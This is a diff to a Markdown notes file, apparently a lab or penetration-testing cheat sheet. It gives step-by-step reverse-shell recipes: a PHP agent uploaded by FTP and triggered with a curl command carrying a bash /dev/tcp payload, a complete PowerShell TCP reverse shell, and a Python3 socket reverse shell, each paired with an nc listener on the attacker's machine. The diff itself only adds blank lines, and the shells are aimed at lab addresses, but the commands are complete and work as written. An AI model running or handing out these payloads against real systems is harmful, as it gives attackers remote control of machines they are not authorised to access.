@@ -235,13 +235,17 @@ If you just run weevely it will give you a list of the different commands you ca
 # Reverse Shells
 ### Creating a reverse shell for Pippin
 1. start a nc session
+
 `nc -nlvp 4449`
 
 2. use ftp to add a php agent to Pippin, i created a php agent called simple.php on my machine
+
 `ftp 10.0.5.25`
+
 `put simple.php`
 
 3. run the curl command
+
 `curl -G "http://10.0.5.25/upload/simple.php" \
 --data-urlencode "cmd=/bin/bash -c '/bin/bash -i >& /dev/tcp/10.0.17.32/4449 0>&1'"`
 
@@ -257,18 +261,22 @@ If you just run weevely it will give you a list of the different commands you ca
 This explains how to create a PowerShell reverse shell that is accessible on Kali.
 
 1. Start a nc session on your kali machine
+
 `nc -nlvp 4449`
 
 2. Run this PowerShell command in the cmd on your Windows machine, replace ATTACKERIP and ATTACKERPORT with your kali machine IP and the nc session port
+
 `powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',ATTACKERPORT); $stream = $client.GetStream();[byte[]]$bytes = 0..65535\|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 \| Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"`
 
 3. Go back to your kali machine and check that the session began successfully. You should now be able to run PowerShell commands from your kali machine through that nc session. 
 
 ## Python3 Command to start an nc session for rocky linux machine
 1. Start a nc session on your kali machine
+
 `nc -nlvp 4449`
 
 2. Run this python command to start the connection
+
 `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.32",4449));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call("/bin/bash",shell=True)'`
 
 3. Go back to the nc session to check and make sure it successfully connected. 
